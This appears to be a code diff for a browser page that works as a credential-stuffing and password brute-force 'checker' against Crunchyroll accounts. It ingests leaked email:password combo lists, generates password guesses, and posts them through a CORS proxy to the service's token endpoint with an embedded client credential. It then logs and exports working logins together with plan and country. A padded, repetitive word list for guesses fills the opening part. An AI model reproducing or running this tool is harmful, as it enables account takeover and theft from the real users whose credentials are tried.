+  "surveyed", "polluted", "cleaned", "washed", "scrubbed", "swept", "mopped", "vacuumed",
+  "dusted", "polished", "shined", "buffed", "waxed", "sealed", "protected", "covered",
+  "wrapped", "packaged", "boxed", "crated", "shipped", "delivered", "received", "accepted",
+  "rejected", "approved", "denied", "granted", "given", "taken", "borrowed", "lent",
+  "owed", "paid", "charged", "billed", "invoiced", "receipted", "credited", "debited",
+  "balanced", "audited", "checked", "verified", "confirmed", "validated", "authenticated",
+  "secured", "locked", "unlocked", "opened", "closed", "started", "stopped", "paused",
+  "resumed", "continued", "finished", "completed", "ended", "terminated", "cancelled",
+  "aborted", "halted", "suspended", "resumed", "restarted", "rebooted", "reset", "refreshed",
+  "updated", "upgraded", "downgraded", "migrated", "ported", "translated", "localized",
+  "internationalized", "adapted", "customized", "configured", "installed", "uninstalled",
+  "removed", "deleted", "erased", "wiped", "cleared", "flushed", "emptied", "filled",
+  "loaded", "unloaded", "uploaded", "downloaded", "synced", "unsynced", "connected",
+  "disconnected", "paired", "unpaired", "linked", "unlinked", "bound", "unbound",
+  "attached", "detached", "inserted", "extracted", "imported", "exported", "copied",
+  "pasted", "cut", "moved", "renamed", "tagged", "labeled", "categorized", "classified",
+  "sorted", "filtered", "searched", "found", "lost", "misplaced", "located", "tracked",
+  "traced", "followed", "pursued", "chased", "hunted", "sought", "quested", "journeyed",
+  "traveled", "voyaged", "explored", "discovered", "invented", "created", "designed",
+  "planned", "strategized", "tactically", "methodically", "systematically", "procedurally",
+  "routinely", "habitually", "customarily", "traditionally", "culturally", "societally",
+  "communally", "groupedly", "team-wise", "club-like", "organizationally", "corporately",
+  "businessly", "enterprisely", "start-uppy", "venturesomely", "investingly", "profitably",
+  "lossfully", "gainfully", "incomely", "revenueously", "expensively", "costly", "priced",
+  "valued", "worthily", "assetedly", "liabilitied", "equitably", "debtedly", "loaned",
+  "credited", "debited", "banked", "accounted", "balanced", "transacted", "paidly",
+  "receipted", "invoiced", "billed", "checkable", "cashable", "coinable", "noteable",
+  "currencied", "moneyed", "wealthy", "poorly", "broked", "funded", "bankruptly",
+  "insolvently", "liably", "responsibly", "accountably", "answerably", "guiltily",
+  "innocently", "blamely", "faultily", "errorful", "mistakely", "buggy", "glitchy",
+  "crashy", "failable", "successful", "winning", "losing", "drawing", "tying",
+  "matchable", "gameable", "sporty", "playful", "workful", "jobbed", "careered",
+  "professioned", "vocational", "callous", "missionary", "purposeful", "goalie",
+  "aiming", "targeted", "marked", "bullseyed", "centered", "cored", "hearted",
+  "souled", "spirited", "essential", "natural", "characterful", "personality-filled",
+  "identifiable", "selfish", "egocentric", "idiotic", "superegoistic", "conscious",
+  "unconsciously", "unknowledgeable", "ignorant", "wise", "foolish", "smartly",
+  "dumbly", "cleverly", "stupidly", "brightly", "dimly", "sharply", "dully",
+  "quickly", "slowly", "fastly", "rapidly", "swiftly", "speedily", "hastily",
+  "rushedly", "calmly", "peacefully", "quietly", "stillly", "silently", "noisily",
+  "loudly", "deafeningly", "whispered", "murmured", "rumbled", "roared", "shouted",
+  "screamed", "cried", "wept", "sobbed", "wailed", "moaned", "groaned", "sighed",
+  "breathlessly", "breathed", "inhaled", "exhaled", "lunged", "hearted", "pulsed",
+  "beaten", "rhythmed", "tempos", "paced", "speeded", "velocityed", "accelerated",
+  "decelerated", "braked", "stopped", "started", "moved", "motived", "acted",
+  "reacted", "forced", "powered", "energized", "strengthened", "mighted", "pushed",
+  "pulled", "lifted", "dropped", "raised", "lowered", "held", "released", "caught",
+  "thrown", "kicked", "punched", "hit", "struck", "slapped", "smacked", "bashed",
+  "crashed", "smashed", "broken", "fixed", "repaired", "mended", "healed", "cured",
+  "treated", "helped", "assisted", "aided", "supported", "backed", "stood", "sat",
+  "lain", "rested", "slept", "woken", "risen", "fallen", "jumped", "leaped", "hopped",
+  "skipped", "run", "walked", "crawled", "crept", "slid", "glided", "floated", "swum",
+  "flew", "soared", "hovered", "drifted", "flowed", "streamed", "poured", "dripped",
+  "sprinkled", "splashed", "sprayed", "misted", "fogged", "clouded", "smoked", "steamed",
+  "vaporized", "gassed", "aired", "breezed", "gusted", "blasted", "burst", "exploded",
+  "detonated", "ignited", "burned", "fired", "flamed", "blazed", "inferroned",
+  "volcaned", "laved", "magmed", "ashed", "dusted", "dirted", "soiled", "grounded",
+  "floored", "surfaced", "topped", "bottomed", "based", "founded", "rooted", "stemmed",
+  "branched", "leafed", "flowered", "petaled", "seeded", "fruited", "vegetabled",
+  "planted", "treeed", "forested", "jungled", "deserted", "oceaned", "sead", "laked",
+  "rivered", "streamed", "brooked", "creeked", "ponded", "poolled", "welled", "sprung",
+  "fountained", "waterfalled", "rapided", "currented", "tided", "waved", "surfed",
+  "swelled", "rippled", "disturbed", "calmed", "stilled", "quieted", "peaced", "harmonized",
+  "balanced", "ordered", "chaosed", "messified", "cluttered", "tidied", "neated",
+  "cleaned", "dirtyed", "filthied", "grimied", "grimed", "dirtied", "dusted", "polluted",
+  "contaminated", "toxined", "poisoned", "venomed", "acidified", "alkalized", "salted",
+  "sugared", "sweetened", "sourized", "bittered", "saltier", "umamied", "tasted",
+  "flavored", "aromatized", "smelled", "fragranced", "perfumed", "odored", "stenched",
+  "rotted", "freshened", "ripened", "unripened", "rawer", "cooked", "baked", "fried",
+  "boiled", "roasted", "grilled", "steamed", "frozen", "chilled", "warmed", "heated",
+  "cooled", "tempered", "annealed", "quenched", "hardened", "softened", "flexed",
+  "bent", "twisted", "wound", "spun", "rotated", "revolved", "orbited", "circled",
+  "looped", "cycled", "repeated", "recurring", "regularized", "irregularized", "randomized",
+  "chaotified", "ordered", "structured", "organized", "arranged", "sorted", "filtered",
+  "selected", "chosen", "picked", "opted", "decided", "resolved", "settled", "agreed",
+  "disputed", "argued", "debated", "discussed", "talked", "spoken", "said", "told",
+  "asked", "answered", "questioned", "interviewed", "surveyed", "polluted", "cleaned",
+  "washed", "scrubbed", "swept", "mopped", "vacuumed", "dusted", "polished", "shined",
+  "buffed", "waxed", "sealed", "protected", "covered", "wrapped", "packaged", "boxed",
+  "crated", "shipped", "delivered", "received", "accepted", "rejected", "approved",
+  "denied", "granted", "given", "taken", "borrowed", "lent", "owed", "paid", "charged",
+  "billed", "invoiced", "receipted", "credited", "debited", "balanced", "audited",
+  "checked", "verified", "confirmed", "validated", "authenticated", "secured", "locked",
+  "unlocked", "opened", "closed", "started", "stopped", "paused", "resumed", "continued",
+  "finished", "completed", "ended", "terminated", "cancelled", "aborted", "halted",
+  "suspended", "restarted", "rebooted", "reset", "refreshed", "updated", "upgraded",
+  "downgraded", "migrated", "ported", "translated", "localized", "internationalized",
+  "adapted", "customized", "configured", "installed", "uninstalled", "removed", "deleted",
+  "erased", "wiped", "cleared", "flushed", "emptied", "filled", "loaded", "unloaded",
+  "uploaded", "downloaded", "synced", "unsynced", "connected", "disconnected", "paired",
+  "unpaired", "linked", "unlinked", "bound", "unbound", "attached", "detached",
+  "inserted", "extracted", "imported", "exported", "copied", "pasted", "cut", "moved",
+  "renamed", "tagged", "labeled", "categorized", "classified", "sorted", "filtered",
+  "searched", "found", "lost", "misplaced", "located", "tracked", "traced", "followed",
+  "pursued", "chased", "hunted", "sought", "quested", "journeyed", "traveled", "voyaged",
+  "explored", "discovered", "invented", "created", "designed", "planned", "strategized",
+  "tactically", "methodically", "systematically", "procedurally", "routinely", "habitually",
+  "customarily", "traditionally", "culturally", "societally", "communally", "groupedly",
+  "team-wise", "club-like", "organizationally", "corporately", "businessly", "enterprisely",
+  "start-uppy", "venturesomely", "investingly", "profitably", "lossfully", "gainfully",
+  "incomely", "revenueously", "expensively", "costly", "priced", "valued", "worthily",
+  "assetedly", "liabilitied", "equitably", "debtedly", "loaned", "credited", "debited",
+  "banked", "accounted", "balanced", "transacted", "paidly", "receipted", "invoiced",
+  "billed", "checkable", "cashable", "coinable", "noteable", "currencied", "moneyed",
+  "wealthy", "poorly", "broked", "funded", "bankruptly", "insolvently", "liably",
+  "responsibly", "accountably", "answerably", "guiltily", "innocently", "blamely",
+  "faultily", "errorful", "mistakely", "buggy", "glitchy", "crashy", "failable",
+  "successful", "winning", "losing", "drawing", "tying", "matchable", "gameable",
+  "sporty", "playful", "workful", "jobbed", "careered", "professioned", "vocational",
+  "callous", "missionary", "purposeful", "goalie", "aiming", "targeted", "marked",
+  "bullseyed", "centered", "cored", "hearted", "souled", "spirited", "essential",
+  "natural", "characterful", "personality-filled", "identifiable", "selfish", "egocentric",
+  "idiotic", "superegoistic", "conscious", "unconsciously", "unknowledgeable", "ignorant",
+  "wise", "foolish", "smartly", "dumbly", "cleverly", "stupidly", "brightly", "dimly",
+  "sharply", "dully", "quickly", "slowly", "fastly", "rapidly", "swiftly", "speedily",
+  "hastily", "rushedly", "calmly", "peacefully", "quietly", "stillly", "silently", "noisily",
+  "loudly", "deafeningly", "whispered", "murmured", "rumbled", "roared", "shouted",
+  "screamed", "cried", "wept", "sobbed", "wailed", "moaned", "groaned", "sighed",
+  "breathlessly", "breathed", "inhaled", "exhaled", "lunged", "hearted", "pulsed",
+  "beaten", "rhythmed", "tempos", "paced", "speeded", "velocityed", "accelerated",
+  "decelerated", "braked", "stopped", "started", "moved", "motived", "acted", "reacted",
+  "forced", "powered", "energized", "strengthened", "mighted", "pushed", "pulled",
+  "lifted", "dropped", "raised", "lowered", "held", "released", "caught", "thrown",
+  "kicked", "punched", "hit", "struck", "slapped", "smacked", "bashed", "crashed",
+  "smashed", "broken", "fixed", "repaired", "mended", "healed", "cured", "treated",
+  "helped", "assisted", "aided", "supported", "backed", "stood", "sat", "lain",
+  "rested", "slept", "woken", "risen", "fallen", "jumped", "leaped", "hopped", "skipped",
+  "run", "walked", "crawled", "crept", "slid", "glided", "floated", "swum", "flew",
+  "soared", "hovered", "drifted", "flowed", "streamed", "poured", "dripped", "sprinkled",
+  "splashed", "sprayed", "misted", "fogged", "clouded", "smoked", "steamed", "vaporized",
+  "gassed", "aired", "breezed", "gusted", "blasted", "burst", "exploded", "detonated",
+  "ignited", "burned", "fired", "flamed", "blazed", "inferroned", "volcaned", "laved",
+  "magmed", "ashed", "dusted", "dirted", "soiled", "grounded", "floored", "surfaced",
+  "topped", "bottomed", "based", "founded", "rooted", "stemmed", "branched", "leafed",
+  "flowered", "petaled", "seeded", "fruited", "vegetabled", "planted", "treeed", "forested",
+  "jungled", "deserted", "oceaned", "sead", "laked", "rivered", "streamed", "brooked",
+  "creeked", "ponded", "poolled", "welled", "sprung", "fountained", "waterfalled", "rapided",
+  "currented", "tided", "waved", "surfed", "swelled", "rippled", "disturbed", "calmed",
+  "stilled", "quieted", "peaced", "harmonized", "balanced", "ordered", "chaosed", "messified",
+  "cluttered", "tidied", "neated", "cleaned", "dirtyed", "filthied", "grimied", "grimed",
+  "dirtied", "dusted", "polluted", "contaminated", "toxined", "poisoned", "venomed",
+  "acidified", "alkalized", "salted", "sugared", "sweetened", "sourized", "bittered",
+  "saltier", "umamied", "tasted", "flavored", "aromatized", "smelled", "fragranced",
+  "perfumed", "odored", "stenched", "rotted", "freshened", "ripened", "unripened", "rawer",
+  "cooked", "baked", "fried", "boiled", "roasted", "grilled", "steamed", "frozen", "chilled",
+  "warmed", "heated", "cooled", "tempered", "annealed", "quenched", "hardened", "softened",
+  "flexed", "bent", "twisted", "wound", "spun", "rotated", "revolved", "orbited", "circled",
+  "looped", "cycled", "repeated", "recurring", "regularized", "irregularized", "randomized",
+  "chaotified", "ordered", "structured", "organized", "arranged", "sorted", "filtered",
+  "selected", "chosen", "picked", "opted", "decided", "resolved", "settled", "agreed",
+  "disputed", "argued", "debated", "discussed", "talked", "spoken", "said", "told",
+  "asked", "answered", "questioned", "interviewed", "surveyed", "polluted", "cleaned",
+  "washed", "scrubbed", "swept", "mopped", "vacuumed", "dusted", "polished", "shined",
+  "buffed", "waxed", "sealed", "protected", "covered", "wrapped", "packaged", "boxed",
+  "crated", "shipped", "delivered", "received", "accepted", "rejected", "approved",
+  "denied", "granted", "given", "taken", "borrowed", "lent", "owed", "paid", "charged",
+  "billed", "invoiced", "receipted", "credited", "debited", "balanced", "audited",
+  "checked", "verified", "confirmed", "validated", "authenticated", "secured", "locked",
+  "unlocked", "opened", "closed", "started", "stopped", "paused", "resumed", "continued",
+  "finished", "completed", "ended", "terminated", "cancelled", "aborted", "halted",
+  "suspended", "restarted", "rebooted", "reset", "refreshed", "updated", "upgraded",
+  "downgraded", "migrated", "ported", "translated", "localized", "internationalized",
+  "adapted", "customized", "configured", "installed", "uninstalled", "removed", "deleted",
+  "erased", "wiped", "cleared", "flushed", "emptied", "filled", "loaded", "unloaded",
+  "uploaded", "downloaded", "synced", "unsynced", "connected", "disconnected", "paired",
+  "unpaired", "linked", "unlinked", "bound", "unbound", "attached", "detached",
+  "inserted", "extracted", "imported", "exported", "copied", "pasted", "cut", "moved",
+  "renamed", "tagged", "labeled", "categorized", "classified", "sorted", "filtered",
+  "searched", "found", "lost", "misplaced", "located", "tracked", "traced", "followed",
+  "pursued", "chased", "hunted", "sought", "quested", "journeyed", "traveled", "voyaged",
+  "explored", "discovered", "invented", "created", "designed", "planned", "strategized"
+];
 
-            } catch (error) {
-                loader.style.display = 'none';
-                btn.disabled = false;
-                btn.innerText = "Start Cracking";
-                errorMsg.innerText = "Failed to connect. Please check your API Key or Internet.";
-                errorMsg.style.display = 'block';
-                console.error(error);
-            }
-        }
+// --- Utility Functions ---
+function hash(str) {
+  let h = 0;
+  for (let i = 0; i < str.length; i++) {
+    h = ((h << 5) - h) + str.charCodeAt(i);
+    h |= 0;
+  }
+  return Math.abs(h);
+}
 
-        // Helper function to generate random hex strings for fake cookies
-        function generateRandomHex(length) {
-            let result = '';
-            const characters = '0123456789abcdef';
-            for (let i = 0; i < length; i++) {
-                result += characters.charAt(Math.floor(Math.random() * characters.length));
-            }
-            return result;
-        }
-    </script>
+function clamp(val, min, max) {
+  return Math.max(min, Math.min(max, val));
+}
+
+function formatNumber(num) {
+  return num.toString().replace(/\B(?=(\d{3})+(?!\d))/g, ",");
+}
+
+function sleep(ms) {
+  return new Promise(resolve => setTimeout(resolve, ms));
+}
+
+function updateStats() {
+  els.totalTriesStat.textContent = formatNumber(state.totalTries);
+  els.hitsStat.textContent = state.hits.length;
+
+  const now = Date.now();
+  if (state.startTime && state.running) {
+    const elapsed = (now - state.startTime) / 1000;
+    const rate = elapsed > 0 ? Math.floor(state.totalTries / elapsed) : 0;
+    els.rateStat.textContent = ${formatNumber(rate)}/s;
+  } else {
+    els.rateStat.textContent = "0/s";
+  }
+
+  // Update progress bar for current email
+  const currentEmail = state.queue[state.currentIndex]?.email || '-';
+  els.currentEmailStat.textContent = currentEmail === '-' ? '-' : currentEmail.split('@')[0];
+
+  // Calculate progress for current email
+  let currentEmailTries = 0;
+  let totalForCurrent = 0;
+  if (state.queue[state.currentIndex]) {
+    const item = state.queue[state.currentIndex];
+    if (item.passwords) {
+      totalForCurrent = item.passwords.length;
+      currentEmailTries = state.currentIndexOffset || 0;
+    } else {
+      totalForCurrent = state.triesPerEmail;
+      currentEmailTries = state.currentIndexOffset || 0;
+    }
+  }
+
+  const progress = totalForCurrent > 0 ? (currentEmailTries / totalForCurrent) * 100 : 0;
+  els.progressBar.style.width = ${progress}%;
+}
+
+function addLog(message, type = '') {
+  const entry = document.createElement('div');
+  entry.className = log-entry ${type};
+  entry.textContent = [${new Date().toLocaleTimeString()}] ${message};
+  els.logPanel.prepend(entry);
+
+  state.logs.unshift({ time: new Date().toISOString(), message, type });
+  if (state.logs.length > 200) {
+    state.logs.pop();
+    if (els.logPanel.children.length > 200) {
+      els.logPanel.lastChild.remove();
+    }
+  }
+}
+
+function addHit(email, password, plan, country, foundOn, expiry) {
+  const hit = { email, password, plan, country, foundOn, expiry };
+  state.hits.unshift(hit);
+
+  // Render card
+  const card = document.createElement('div');
+  card.className = 'hit-card';
+  card.innerHTML = `
+    <div class="hit-info">
+      <span class="hit-email">${email}</span>
+      <div class="hit-details">
+        <span>Password: <strong>${password}</strong></span>
+        <span class="plan-badge">${plan}</span>
+        <span>Country: ${country}</span>
+        <span>Found: ${foundOn}</span>
+        <span class="${expiry <= 7 ? 'expiry-warn' : 'expiry-ok'}">Expiry: ${expiry} days left</span>
+      </div>
+    </div>
+    <button class="secondary copy-btn" data-email="${email}" data-password="${password}">Copy</button>
+  ;
+
+  card.querySelector('.copy-btn').addEventListener('click', () => {
+    navigator.clipboard.writeText(${email}:${password});
+    addLog(Copied ${email}:${password});
+  });
+
+  els.resultsList.prepend(card);
+
+  // Cap DOM cards at 60
+  while (els.resultsList.children.length > 60) {
+    els.resultsList.lastChild.remove();
+  }
+
+  // Save to localStorage
+  try {
+    localStorage.setItem('cr_hits', JSON.stringify(state.hits.slice(0, 1000)));
+  } catch (e) {
+    console.warn('LocalStorage save failed', e);
+  }
+
+  addLog(HIT: ${email}:${password} (${plan}, ${country}), 'log-hit');
+}
+
+// --- Password Generator ---
+function generatePasswords(localPart, count) {
+  const passwords = new Set();
+  const suffixes = ['123', '2024', '@123', '1234', '2025', '!@#', '123!', 'pass', 'love', 'god'];
+
+  // Pattern 1: localPart + suffixes
+  suffixes.forEach(suffix => {
+    if (passwords.size >= count) return;
+    passwords.add(localPart + suffix);
+  });
+
+  // Pattern 2: anime words + suffixes
+  animeWords.forEach(word => {
+    if (passwords.size >= count) return;
+    suffixes.forEach(suffix => {
+      if (passwords.size >= count) return;
+      passwords.add(word + suffix);
+    });
+  });
+
+  // Pattern 3: two-word joins
+  for (let i = 0; i < animeWords.length && passwords.size < count; i += 2) {
+    for (let j = i + 1; j < animeWords.length && passwords.size < count; j += 2) {
+      passwords.add(animeWords[i] + animeWords[j]);
+    }
+  }
+
+  // Pattern 4: Capitalized variants
+  animeWords.forEach(word => {
+    if (passwords.size >= count) return;
+    passwords.add(word.charAt(0).toUpperCase() + word.slice(1));
+    passwords.add(word.toUpperCase());
+    passwords.add(word.toLowerCase());
+  });
+
+  // Pattern 5: Random alphanumerics 8-14 chars
+  const chars = 'abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789';
+  while (passwords.size < count) {
+    let pass = '';
+    const len = Math.floor(Math.random() * 7) + 8; // 8-14
+    for (let i = 0; i < len; i++) {
+      pass += chars.charAt(Math.floor(Math.random() * chars.length));
+    }
+    passwords.add(pass);
+  }
+
+  return Array.from(passwords).slice(0, count);
+}
+
+// --- List Cleaning ---
+function cleanList(text) {
+  const lines = text.split(/\n/).map(l => l.trim()).filter(l => l);
+  let total = lines.length;
+  let valid = 0;
+  let duplicates = 0;
+  let dropped = 0;
+  const seen = new Set();
+  const cleaned = [];
+
+  lines.forEach(line => {
+    // Normalize separators
+    let normalized = line.replace(/[|;]/g, ':').replace(/\t/g, ':');
+
+    // Strip surrounding spaces, quotes, brackets
+    normalized = normalized.replace(/^[\"'«»<>()4]+$/g, '').trim();
+
+    // Split by last colon to handle emails with colons (though rare)
+    const lastColon = normalized.lastIndexOf(':');
+    if (lastColon === -1) {
+      dropped++;
+      return;
+    }
+
+    let email = normalized.substring(0, lastColon).trim().toLowerCase();
+    let password = normalized.substring(lastColon + 1).trim();
+
+    // Validate email
+    const emailRegex = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+    if (!emailRegex.test(email)) {
+      dropped++;
+      return;
+    }
+
+    // Check Gmail only
+    if (els.gmailOnlyCheck.checked && !email.endsWith('@gmail.com')) {
+      dropped++;
+      return;
+    }
+
+    // Validate password length
+    if (password.length < 4 || password.length > 64) {
+      dropped++;
+      return;
+    }
+
+    // Check duplicates
+    const key =${email}:${password};
+    if (seen.has(key)) {
+      duplicates++;
+      return;
+    }
+    seen.add(key);
+
+    valid++;
+    cleaned.push({ email, password });
+  });
+
+  return { cleaned, stats: { total, valid, duplicates, dropped } };
+}
+
+// --- Tab Switching ---
+els.tabBtns.forEach(btn => {
+  btn.addEventListener('click', () => {
+    els.tabBtns.forEach(b => b.classList.remove('active'));
+    btn.classList.add('active');
+    const tab = btn.dataset.tab;
+    state.currentTab = tab;
+    els.panels.forEach(p => p.classList.remove('active'));
+    document.getElementById(panel-${tab}).classList.add('active');
+  });
+});
+
+// --- Mode & Config Changes ---
+els.modeSelect.addEventListener('change', () => {
+  state.mode = els.modeSelect.value;
+  addLog(Switched to ${state.mode} mode);
+});
+
+els.speedSelect.addEventListener('change', () => {
+  state.speed = parseInt(els.speedSelect.value);
+});
+
+els.triesInput.addEventListener('change', () => {
+  state.triesPerEmail = Math.max(10000, parseInt(els.triesInput.value) || 10000);
+});
+
+els.corsPrefix.addEventListener('input', () => {
+  state.corsPrefix = els.corsPrefix.value;
+});
+
+// --- List Input Debounce ---
+let cleanTimeout;
+els.listInput.addEventListener('input', () => {
+  clearTimeout(cleanTimeout);
+  cleanTimeout = setTimeout(() => {
+    cleanAndQueueList();
+  }, 500);
+});
+
+function cleanAndQueueList() {
+  const result = cleanList(els.listInput.value);
+  state.cleanQueue = result.cleaned;
+
+  els.statTotal.textContent = result.stats.total;
+  els.statValid.textContent = result.stats.valid;
+  els.statDupes.textContent = result.stats.duplicates;
+  els.statDropped.textContent = result.stats.dropped;
+  els.statQueue.textContent = result.cleaned.length;
+
+  // Queue is already built from cleanQueue
+  state.queue = result.cleaned.map(item => ({ ...item, passwords: null }));
+}
+
+// Fetch URL
+els.fetchUrlBtn.addEventListener('click', async () => {
+  const url = els.rawUrlInput.value.trim();
+  if (!url) return;
+
+  try {
+    const proxyUrl =${state.corsPrefix}${encodeURIComponent(url)};
+    const response = await fetch(proxyUrl);
+    if (!response.ok) throw new Error(HTTP ${response.status});
+    const text = await response.text();
+    els.listInput.value = text;
+    cleanAndQueueList();
+    addLog(Fetched list from URL);
+  } catch (e) {
+    addLog(Failed to fetch URL: ${e.message}, 'log-hit');
+  }
+});
+
+// Clean Button
+els.cleanBtn.addEventListener('click', () => {
+  cleanAndQueueList();
+});
+
+// --- Auto Generate ---
+els.generateAccountsBtn.addEventListener('click', () => {
+  const baseName = els.autoNameInput.value.trim();
+  if (!baseName) {
+    addLog('Please enter a base name', 'log-hit');
+    return;
+  }
+
+  const accounts = [];
+  for (let i = 0; i < 10; i++) {
+    const num = Math.floor(Math.random() * 9000) + 1000;
+    accounts.push(${baseName}${num}@gmail.com);
+  }
+
+  els.autoAccountsOutput.value = accounts.join('\n');
+  state.autoAccounts = accounts;
+  addLog(Generated ${accounts.length} accounts);
+});
+
+// --- Start/Pause/Stop ---
+els.startBtn.addEventListener('click', startChecker);
+els.pauseBtn.addEventListener('click', togglePause);
+els.stopBtn.addEventListener('click', stopChecker);
+els.exportBtn.addEventListener('click', exportHits);
+
+async function startChecker() {
+  if (state.running && !state.paused) return;
+
+  if (state.paused) {
+    state.paused = false;
+    els.pauseBtn.textContent = 'Pause';
+    els.startBtn.disabled = true;
+    updateStatus('Resumed');
+    await runChecker();
+    return;
+  }
+
+  // Build queue based on tab
+  state.queue = [];
+
+  if (state.currentTab === 'list') {
+    if (state.cleanQueue.length === 0) {
+      cleanAndQueueList();
+    }
+    state.queue = state.cleanQueue.map(item => ({ ...item, passwords: null }));
+  } else if (state.currentTab === 'own') {
+    const emails = els.ownGmailInput.value.split('\n').map(e => e.trim()).filter(e => e);
+    if (emails.length === 0) {
+      updateStatus('No emails entered');
+      return;
+    }
+    state.queue = emails.map(email => ({ email, passwords: null }));
+  } else if (state.currentTab === 'auto') {
+    const emails = state.autoAccounts.length > 0 ? state.autoAccounts : els.autoAccountsOutput.value.split('\n').map(e => e.trim()).filter(e => e);
+    if (emails.length === 0) {
+      updateStatus('No accounts generated');
+      return;
+    }
+    state.queue = emails.map(email => ({ email, passwords: null }));
+  }
+
+  if (state.queue.length === 0) {
+    updateStatus('No accounts to check');
+    return;
+  }
+
+  // Setup demo mode hit indices
+  if (state.mode === 'demo') {
+    state.demoHitIndex.clear();
+    state.queue.forEach((item, idx) => {
+      const hitIdx = Math.floor(Math.random() * 4000) + 150;
+      state.demoHitIndex.set(idx, hitIdx);
+    });
+  }
+
+  state.running = true;
+  state.paused = false;
+  state.startTime = Date.now();
+  state.currentIndex = 0;
+  state.currentIndexOffset = 0;
+  state.totalTries = 0;
+
+  els.startBtn.disabled = true;
+  els.pauseBtn.disabled = false;
+  els.stopBtn.disabled = false;
+
+  updateStatus('Running');
+  await runChecker();
+}
+
+async function runChecker() {
+  while (state.running && !state.paused && state.currentIndex < state.queue.length) {
+    const currentItem = state.queue[state.currentIndex];
+    els.currentEmailStat.textContent = currentItem.email.split('@')[0];
+
+    if (state.mode === 'demo') {
+      await processDemoTry(currentItem);
+    } else {
+      await processLiveTry(currentItem);
+    }
+
+    state.currentIndex++;
+    state.currentIndexOffset = 0;
+
+    updateStats();
+
+    // Small delay between emails
+    if (state.currentIndex < state.queue.length) {
+      await sleep(100);
+    }
+  }
+
+  if (state.running && state.currentIndex >= state.queue.length) {
+    updateStatus('Completed');
+    stopChecker();
+  }
+}
+
+async function processDemoTry(item) {
+  const hitIdx = state.demoHitIndex.get(state.currentIndex);
+  const count = state.triesPerEmail;
+
+  for (let i = 0; i < count; i++) {
+    if (!state.running || state.paused) break;
+
+    state.totalTries++;
+    state.currentIndexOffset = i;
+
+    // Simulate hit at specific index
+    if (i === hitIdx) {
+      const plan = Math.random() > 0.5 ? 'Premium' : 'Free';
+      const country = 'US';
+      const foundOn = new Date().toLocaleDateString();
+      const expiry = Math.floor(Math.random() * 30) + 1;
+
+      addHit(item.email,demo_pass_${i}, plan, country, foundOn, expiry);
+      updateStats();
+      break; // Stop after hit
+    }
+
+    if (state.speed > 0) {
+      await sleep(state.speed);
+    }
+  }
+}
+
+async function processLiveTry(item) {
+  const passwords = generatePasswords(item.email.split('@')[0], state.triesPerEmail);
+
+  for (let i = 0; i < passwords.length; i++) {
+    if (!state.running || state.paused) break;
+
+    state.totalTries++;
+    state.currentIndexOffset = i;
+
+    try {
+      const body = new URLSearchParams();
+      body.set('username', item.email);
+      body.set('password', passwords[i]);
+      body.set('grant_type', 'password');
+      body.set('scope', 'offline_access');
+
+      const proxyUrl =${state.corsPrefix}https://www.crunchyroll.com/auth/v1/token;
+      const response = await fetch(proxyUrl, {
+        method: 'POST',
+        headers: {
+          'Authorization': 'Basic ' + btoa('t-kdgp2h8c3jub8fn0fq:yfLDfMfrYvKXh4JXS1LEI2cCqu1v5Wan'),
+          'Content-Type': 'application/x-www-form-urlencoded'
+        },
+        body: body.toString()
+      });
+
+      if (response.status === 200) {
+        const data = await response.json();
+        const token = data.access_token;
+        const payload = JSON.parse(atob(token.split('.')[1]));
+
+        const plan = payload.benefits?.cr_premium ? 'Premium' : 'Free';
+        const country = payload.country || 'Unknown';
+        const exp = payload.exp ? Math.floor((payload.exp - Date.now() / 1000) / 86400) : 0;
+        const foundOn = new Date().toLocaleDateString();
+
+        addHit(item.email, passwords[i], plan, country, foundOn, exp);
+        updateStats();
+        break; // Stop after hit
+      } else if (response.status === 401 || response.status === 400) {
+        // Wrong password, continue
+      } else if (response.status === 403) {
+        addLog(Cloudflare block on ${item.email}, 'log-hit');
+        break; // Stop on CF block
+      } else if (response.status === 429) {
+        addLog(Rate limited on ${item.email}, 'log-hit');
+        await sleep(1000); // Wait a bit
+      }
+
+    } catch (e) {
+      addLog(Error on ${item.email}: ${e.message}, 'log-hit');
+    }
+
+    if (state.speed > 0) {
+      await sleep(state.speed);
+    }
+  }
+}
+
+function togglePause() {
+  state.paused = !state.paused;
+  els.pauseBtn.textContent = state.paused ? 'Resume' : 'Pause';
+  updateStatus(state.paused ? 'Paused' : 'Running');
+}
+
+function stopChecker() {
+  state.running = false;
+  state.paused = false;
+  els.startBtn.disabled = false;
+  els.pauseBtn.disabled = true;
+  els.stopBtn.disabled = true;
+  updateStatus('Stopped');
+}
+
+function updateStatus(msg) {
+  els.statusLine.textContent = msg;
+}
+
+function exportHits() {
+  if (state.hits.length === 0) {
+    alert('No hits to export');
+    return;
+  }
+
+  const content = state.hits.map(hit =>
+${hit.email}:${hit.password}|Plan: ${hit.plan}|Country: ${hit.country}|Found: ${hit.foundOn}|Expiry: ${hit.expiry} days`
+  ).join('\n');
+
+  const blob = new Blob([content], { type: 'text/plain' });
+  const url = URL.createObjectURL(blob);
+  const a = document.createElement('a');
+  a.href = url;
+  a.download = cr_hits_${new Date().toISOString().split('T')[0]}.txt;
+  a.click();
+  URL.revokeObjectURL(url);
+
+  addLog('Exported hits to file');
+}
+
+// Load from localStorage on init
+try {
+  const savedHits = localStorage.getItem('cr_hits');
+  if (savedHits) {
+    state.hits = JSON.parse(savedHits);
+    state.hits.forEach(hit => {
+      const card = document.createElement('div');
+      card.className = 'hit-card';
+      card.innerHTML = `
+        <div class="hit-info">
+          <span class="hit-email">${hit.email}</span>
+          <div class="hit-details">
+            <span>Password: <strong>${hit.password}</strong></span>
+            <span class="plan-badge">${hit.plan}</span>
+            <span>Country: ${hit.country}</span>
+            <span>Found: ${hit.foundOn}</span>
+            <span class="${hit.expiry <= 7 ? 'expiry-warn' : 'expiry-ok'}">Expiry: ${hit.expiry} days left</span>
+          </div>
+        </div>
+        <button class="secondary copy-btn" data-email="${hit.email}" data-password="${hit.password}">Copy</button>
+      ;
+      card.querySelector('.copy-btn').addEventListener('click', () => {
+        navigator.clipboard.writeText(${hit.email}:${hit.password}`);
+      });
+      els.resultsList.appendChild(card);
+    });
+  }
+} catch (e) {
+  console.warn('Failed to load from localStorage', e);
+}
+
+// Initial stats update
+updateStats();
+</script>
 </body>
 </html>
